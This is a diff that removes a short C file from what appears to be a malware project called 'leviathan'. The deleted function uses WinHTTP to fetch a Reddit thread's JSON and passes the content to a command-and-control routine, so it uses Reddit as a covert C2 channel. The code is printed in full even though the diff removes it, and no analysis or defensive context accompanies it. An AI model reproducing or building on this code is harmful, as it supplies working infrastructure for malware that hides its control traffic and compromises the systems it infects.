@@ -1,2 +1,0 @@
-#include "../include/leviathan.h"
-void c2_reddit_fetch(void){HINTERNET h=WinHttpOpen(L"Leviathan/Omega",0,0,0,0);HINTERNET c=WinHttpConnect(h,L"www.reddit.com",443,0);HINTERNET r=WinHttpOpenRequest(c,L"GET",L"/r/lv_c2/comments/POST_ID.json",0,0,0,WINHTTP_FLAG_SECURE);WinHttpSendRequest(r,0,0,0,0,0,0);WinHttpReceiveResponse(r,0);u8 b[8192];DWORD rd;WinHttpReadData(r,b,sizeof(b)-1,&rd);if(rd>0)lv_c2_send(b,rd);WinHttpCloseHandle(r);WinHttpCloseHandle(c);WinHttpCloseHandle(h);}
